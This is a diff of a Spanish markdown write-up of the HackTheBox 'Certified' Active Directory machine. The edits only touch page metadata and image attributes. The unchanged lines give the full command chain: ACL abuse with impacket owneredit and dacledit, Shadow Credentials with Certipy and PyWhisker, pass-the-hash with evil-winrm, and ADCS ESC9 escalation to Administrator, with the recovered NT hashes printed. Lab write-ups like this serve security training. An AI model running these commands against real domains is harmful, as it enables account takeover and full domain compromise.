@@ -2,18 +2,18 @@
 draft = false
 date = 2026-05-23T02:59:04Z
 title = "Certified Machine - HackTheBox"
-description = ""
+kind = "machine"
+os = "Windows"
+difficulty = "Medium"
+description = "Writeup de Certified (HTB, Medium): Active Directory con brecha asumida, abuso de ACLs (WriteOwner y GenericWrite), Shadow Credentials con Certipy y PyWhisker, y escalada a Administrator con ADCS ESC9."
 slug = ""
 authors = []
-tags = []
+tags = ["ADCS"]
 categories = []
 externalLink = ""
 series = []
 +++
 
--------------------------
-- Tags: #Machine #Windows #Medium #ADCS
-----------------
 
 # Introducción
 
@@ -37,7 +37,7 @@ El escaneo de puertos revela servicios típicos de un entorno Windows con Active
 nmap -p- --open -sS --min-rate 5000 -n -Pn 10.129.231.186 -oG allPorts
 ```
 
-<img src="/images/Pasted image 20260522164731.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Enumeración Nmap" width="507" height="435" decoding="async" src="/images/Pasted image 20260522164731.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Escaneando los servicios y las versiones que corren en los puertos encontrados anteriormente, se obtienen los siguientes resultados
 
@@ -47,11 +47,11 @@ nmap -p53,88,135,139,389,445,464,593,636,3268,3269,5985,9389,49667,49693,49694,4
 
 En el resultado del escaneo, podemos ver el nombre de dominio `certified.htb`
 
-<img src="/images/Pasted image 20260522165538.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Enumeración Nmap" width="882" height="657" loading="lazy" decoding="async" src="/images/Pasted image 20260522165538.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Procederemos a agregarlo a nuestro `/etc/hosts`
 
-<img src="/images/Pasted image 20260522165859.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Enumeración Nmap" width="611" height="51" loading="lazy" decoding="async" src="/images/Pasted image 20260522165859.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Enumeración SMB
 
@@ -63,7 +63,7 @@ netexec smb certified.htb -u 'judith.mader' -p 'judith09'
 
 y tenemos como resultado que el dominio acepta las credenciales
 
-<img src="/images/Pasted image 20260522170221.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Enumeración SMB" width="1246" height="46" loading="lazy" decoding="async" src="/images/Pasted image 20260522170221.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Ahora revisamos si nuestro usuario tiene acceso a algún recurso compartido por `SMB`.
 
@@ -73,7 +73,7 @@ netexec smb certified.htb -u 'judith.mader' -p 'judith09' --shares
 
 El usuario posee acceso de lectura a los compartidos por defecto del dominio (**IPC$, NETLOGON y SYSVOL**), sin evidencia de datos sensibles en esta etapa.
 
-<img src="/images/Pasted image 20260522170247.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Enumeración SMB" width="1244" height="196" loading="lazy" decoding="async" src="/images/Pasted image 20260522170247.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Dentro de estos directorios no encontramos nada interesante.
 
@@ -87,7 +87,7 @@ ldapsearch -x -H ldap://10.129.231.186 -D 'certified\judith.mader' -w 'judith09'
 
 La enumeración LDAP permite identificar múltiples cuentas de usuario dentro del dominio.
 
-<img src="/images/Pasted image 20260522170427.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Enumeración LDAP" width="969" height="135" loading="lazy" decoding="async" src="/images/Pasted image 20260522170427.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Se filtran los valores de `userPrincipalName` para construir una lista de usuarios del dominio.
 
@@ -97,7 +97,7 @@ ldapsearch -x -H ldap://10.129.231.186 -D 'certified\judith.mader' -w 'judith09'
 
 Teniendo como resultado lo siguiente
 
-<img src="/images/Pasted image 20260522170506.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Enumeración LDAP" width="335" height="136" loading="lazy" decoding="async" src="/images/Pasted image 20260522170506.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Enumeración de Active Directory
 
@@ -113,7 +113,7 @@ bloodhound-python -u 'judith.mader' -p 'judith09' -d certified.htb -ns 10.129.23
 
 La recolección inicial falla debido a discrepancias de tiempo entre el atacante y el controlador de dominio.
 
-<img src="/images/Pasted image 20260522170808.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Recolectar datos .zip" width="1004" height="329" loading="lazy" decoding="async" src="/images/Pasted image 20260522170808.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Para solucionar esto utilizaremos `faketime` y  `ntpdate` de la siguiente forma
 
@@ -123,7 +123,7 @@ faketime "$(ntpdate -q 10.129.231.186 | cut -d ' ' -f 1,2)" bloodhound-python -u
 
 Así obtenemos nuestro archivo `.zip` que deberemos cargar en `Bloodhound`
 
-<img src="/images/Pasted image 20260522171959.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Recolectar datos .zip" width="1150" height="313" loading="lazy" decoding="async" src="/images/Pasted image 20260522171959.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 ## Preparar docker con Bloodhound
 
@@ -143,7 +143,7 @@ docker-compose up -d
 
 Posteriormente accedemos desde nuestro navegador a `localhost:8080` y se nos abrirá la interaz de `Bloodhound`
 
-<img src="/images/Pasted image 20260306232542.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Preparar docker con Bloodhound" width="1110" height="851" loading="lazy" decoding="async" src="/images/Pasted image 20260306232542.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 En el apartado de correo pondremos `admin`, y para obtener la contraseña habrá que leer los logs de nuestro contenedor con el siguiente comando
 
@@ -151,15 +151,15 @@ En el apartado de correo pondremos `admin`, y para obtener la contraseña habrá
 docker-compose logs
 ```
 
-<img src="/images/Pasted image 20260522172320.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Preparar docker con Bloodhound" width="722" height="245" loading="lazy" decoding="async" src="/images/Pasted image 20260522172320.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 En este apartado deberemos subir el `.zip` que obtuvimos anteriormente
 
-<img src="/images/Pasted image 20260306232728.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Preparar docker con Bloodhound" width="726" height="767" loading="lazy" decoding="async" src="/images/Pasted image 20260306232728.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 y luego vamos a `Administration`, y esperamos hasta que aparezca `Complete`
 
-<img src="/images/Pasted image 20260306232824.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Preparar docker con Bloodhound" width="1376" height="488" loading="lazy" decoding="async" src="/images/Pasted image 20260306232824.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Análisis de AD con BloodHound
 
@@ -167,7 +167,7 @@ Como bien sabemos, tenemos las credenciales del usuario `judith.mader` por tanto
 
 Vemos que `judith.mader` tiene permisos `WriteOwner` sobre el grupo `MANAGEMENT`, lo que permite cambiar el propietario (owner) de un objeto, en este caso el grupo `MANAGEMENT`.
 
-<img src="/images/Pasted image 20260522175842.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Análisis de AD con BloodHound" width="1350" height="306" loading="lazy" decoding="async" src="/images/Pasted image 20260522175842.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 -----
 
@@ -177,7 +177,7 @@ Lo que haremos inicialmente será tomar propiedad del grupo `MANAGEMENT` aprovec
 impacket-owneredit -action write -new-owner 'judith.mader' -target 'MANAGEMENT' 'certified.htb'/'judith.mader':'judith09'
 ```
 
-<img src="/images/Pasted image 20260522185138.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Análisis de AD con BloodHound" width="886" height="145" loading="lazy" decoding="async" src="/images/Pasted image 20260522185138.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Para modificar los miembros del grupo `MANAGEMENT`, debemos modificar la DACL del grupo, y otorgarle `WriteMembers` a `judith.mader`.
 
@@ -189,7 +189,7 @@ ldapsearch -x -H ldap://10.129.231.186 -D 'judith.mader@certified.htb' -w 'judit
 
 Obteniendo lo siguiente `dn: CN=Management,CN=Users,DC=certified,DC=htb`
 
-<img src="/images/Pasted image 20260522185920.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Análisis de AD con BloodHound" width="939" height="337" loading="lazy" decoding="async" src="/images/Pasted image 20260522185920.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Procedemos a  modificar la DACL del grupo, y otorgarle `WriteMembers` a `judith.mader`.
 
@@ -197,7 +197,7 @@ Procedemos a  modificar la DACL del grupo, y otorgarle `WriteMembers` a `judith.
 impacket-dacledit -action 'write' -rights 'WriteMembers' -principal 'judith.mader' -target-dn 'CN=Management,CN=Users,DC=certified,DC=htb' 'certified.htb'/'judith.mader':'judith09'
 ```
 
-<img src="/images/Pasted image 20260522190043.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Análisis de AD con BloodHound" width="1296" height="100" loading="lazy" decoding="async" src="/images/Pasted image 20260522190043.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Ahora podemos agregar al usuario `judith.mader` al grupo `MANAGEMENT`, de la siguiente forma
 
@@ -213,11 +213,11 @@ net rpc group members "MANAGEMENT" -U "certified.htb"/"judith.mader"%"judith09" 
 
 Viendo que nuestro usuario se ha agregado al grupo correctamente
 
-<img src="/images/Pasted image 20260522190547.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Análisis de AD con BloodHound" width="1020" height="150" loading="lazy" decoding="async" src="/images/Pasted image 20260522190547.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Si vemos el `Outbound Object control` del grupo `MANAGEMENT`, vemos que este grupo tiene permisos `GenericWrite` sobre el usuario `MANAGEMENT_SVC`
 
-<img src="/images/Pasted image 20260522190748.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Análisis de AD con BloodHound" width="1089" height="241" loading="lazy" decoding="async" src="/images/Pasted image 20260522190748.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Ahora debemos explotar `Shadow Credentials`, Podemos utilizar `Certipy` o `PyWhisker`.
 
@@ -233,7 +233,7 @@ Para obtener el `HASH NT` de `MANAGEMENT_SVC` con `Certipy` podemos utilizar el 
 faketime "$(ntpdate -q 10.129.1.220 | cut -d ' ' -f 1,2)" certipy-ad shadow auto -u 'judith.mader@certified.htb' -p 'judith09' -account 'management_svc' -dc-ip 10.129.1.220 -dc-host certified.htb
 ```
 
-<img src="/images/Pasted image 20260522195330.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Shadow Credentials con Certipy" width="1615" height="385" loading="lazy" decoding="async" src="/images/Pasted image 20260522195330.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Obteniendo el siguiente HASH NT
 
@@ -289,7 +289,7 @@ Una vez dentro del grupo `MANAGEMENT`, abusamos de la ACL `GenericWrite` para ob
 python3 pywhisker.py -d "certified.htb" -u "judith.mader" -p "judith09" --target "management_svc" --action "add"
 ```
 
-<img src="/images/Pasted image 20260522200228.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Obtener HASH NT con PyWhisker" width="1072" height="318" loading="lazy" decoding="async" src="/images/Pasted image 20260522200228.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Esto nos proporcionará un certificado PFX, el cual utilizaremos para autenticarnos como el usuario `management_svc`.  
 Usando este certificado, obtenemos un TGT para dicho usuario mediante `PKINITtools`.
@@ -298,7 +298,7 @@ Usando este certificado, obtenemos un TGT para dicho usuario mediante `PKINITtoo
 faketime "$(ntpdate -q 10.129.1.220 | cut -d ' ' -f 1,2)" python3 ../../PKINITtools/gettgtpkinit.py -cert-pfx 4Gz16c4z.pfx certified.htb/management_svc -pfx-pass 'ijOEvJpAhhjXvY1kKIJc' management_svc.ccache
 ```
 
-<img src="/images/Pasted image 20260522201150.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Obtener HASH NT con PyWhisker" width="1702" height="119" loading="lazy" decoding="async" src="/images/Pasted image 20260522201150.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Se genera un TGT de Kerberos asociado al usuario comprometido, el cual se exporta para su uso posterior. A partir de este ticket, se utiliza `getnthash.py` del mismo toolkit para obtener el hash NTLM del usuario `management_svc`.
 
@@ -312,7 +312,7 @@ faketime "$(ntpdate -q 10.129.1.220 | cut -d ' ' -f 1,2)" python3 ../../PKINITto
 
 Finalmente obtenemos el HASH NT `a091c1832bcdd4677c28b5a6a1295584` de `MANAGEMENT_SVC`
 
-<img src="/images/Pasted image 20260522201429.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Obtener HASH NT con PyWhisker" width="1614" height="143" loading="lazy" decoding="async" src="/images/Pasted image 20260522201429.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Ahora podemos utilizar este hash para autenticarnos con `evil-winrm`, de la siguiente forma
 
@@ -322,11 +322,11 @@ evil-winrm -i certified.htb -u management_svc -H a091c1832bcdd4677c28b5a6a129558
 
 y vemos que nos conectamos exitosamente
 
-<img src="/images/Pasted image 20260522195536.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Obtener HASH NT con PyWhisker" width="1050" height="176" loading="lazy" decoding="async" src="/images/Pasted image 20260522195536.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Ahora podemos encontrar y leer la flag de `user.txt`
 
-<img src="/images/Pasted image 20260522195614.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Obtener HASH NT con PyWhisker" width="778" height="49" loading="lazy" decoding="async" src="/images/Pasted image 20260522195614.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Movimiento Lateral
 
@@ -334,7 +334,7 @@ Como ahora tenemos acceso al usuario `MANAGEMENT_SVC`, podemos enumerar los priv
 
 Vemos que la cuenta comprometida `MANAGEMENT_SVC`, a la cual tenemos acceso mediante su hash NTLM, posee permisos `GenericAll` sobre el usuario `CA_OPERATOR`, lo que nos otorga control total sobre dicho objeto y permite realizar acciones como restablecer su contraseña o modificar sus atributos.
 
-<img src="/images/Pasted image 20260522210900.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Movimiento Lateral" width="880" height="191" loading="lazy" decoding="async" src="/images/Pasted image 20260522210900.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Por lo cual podemos obtener el `HASH NT` de `CA_OPERATOR`, de la misma forma que hicimos con `MANAGEMENT_SVC`, pero ahora usando el `HASH`
 
@@ -344,7 +344,7 @@ faketime "$(ntpdate -q 10.129.1.220 | cut -d ' ' -f 1,2)" certipy-ad shadow auto
 
 Obteniendo el hash de `ca_operator : 0ef3298edfc59e0cd07c56d829eea9c6`
 
-<img src="/images/Pasted image 20260522214508.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Movimiento Lateral" width="1625" height="358" loading="lazy" decoding="async" src="/images/Pasted image 20260522214508.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Escalada de privilegios
 
@@ -356,7 +356,7 @@ certipy-ad find -u ca_operator@certified.htb -hashes ':0ef3298edfc59e0cd07c56d82
 
 Se confirma la presencia del servicio ADCS (Active Directory Certificate Services) dentro del dominio, lo que indica la existencia de una infraestructura de emisión de certificados.
 
-<img src="/images/Pasted image 20260522220254.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Escalada de privilegios" width="934" height="236" loading="lazy" decoding="async" src="/images/Pasted image 20260522220254.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 A partir de esto, se procede a enumerar las plantillas de certificados disponibles con el objetivo de identificar configuraciones inseguras o vulnerabilidades que puedan ser explotadas para escalar privilegios dentro del entorno.
 
@@ -378,7 +378,7 @@ certipy-ad account update -username management_svc@certified.htb -hashes a091c18
 
 Teniendo como resultado que el cambio fue exitoso
 
-<img src="/images/Pasted image 20260522220810.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Escalada de privilegios" width="1189" height="148" loading="lazy" decoding="async" src="/images/Pasted image 20260522220810.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Una vez modificado temporalmente el `UPN` del usuario `CA_OPERATOR`, se solicita un certificado utilizando la plantilla vulnerable.
 
@@ -388,7 +388,7 @@ certipy-ad req -username ca_operator@certified.htb -hashes 0ef3298edfc59e0cd07c5
 
 Si la modificación es efectiva, la CA emite un certificado asociado a la identidad del Administrador del dominio.
 
-<img src="/images/Pasted image 20260522221557.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Escalada de privilegios" width="1221" height="238" loading="lazy" decoding="async" src="/images/Pasted image 20260522221557.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Ahora modificamos nuevamente el `UPN` de `CA_OPERATOR` al que tenía inicialmente, con el siguiente comando
 
@@ -398,7 +398,7 @@ certipy-ad account update -username management_svc@certified.htb -hashes a091c18
 
 Viendo que el cambio fue exitoso
 
-<img src="/images/Pasted image 20260522221826.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Escalada de privilegios" width="1160" height="152" loading="lazy" decoding="async" src="/images/Pasted image 20260522221826.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Finalmente, se utiliza el archivo `.pfx` obtenido para autenticarse como el usuario `Administrator` mediante ``Certipy``
 
@@ -408,7 +408,7 @@ faketime "$(ntpdate -q 10.129.1.220 | cut -d ' ' -f 1,2)" certipy-ad auth -pfx a
 
 Obteniendo el hash NTLM del usuario `administrator : 0d5b49608bbce1751f708748f67e2d34`
 
-<img src="/images/Pasted image 20260522222143.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Escalada de privilegios" width="1348" height="230" loading="lazy" decoding="async" src="/images/Pasted image 20260522222143.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Ahora podemos autenticarnos con `evilwinrm` como `administrator`, de la siguiente forma
 
@@ -418,11 +418,11 @@ evil-winrm -i certified.htb -u Administrator -H 0d5b49608bbce1751f708748f67e2d34
 
 y entramos exitosamente como el usuario `administrator`
 
-<img src="/images/Pasted image 20260522222320.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Escalada de privilegios" width="1051" height="215" loading="lazy" decoding="async" src="/images/Pasted image 20260522222320.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Ahora podemos leer la `root.txt`, y finalmente comprometimos totalmente la máquina víctima y el DC
 
-<img src="/images/Pasted image 20260522222408.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Certified Machine: Escalada de privilegios" width="773" height="52" loading="lazy" decoding="async" src="/images/Pasted image 20260522222408.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Conclusión
 
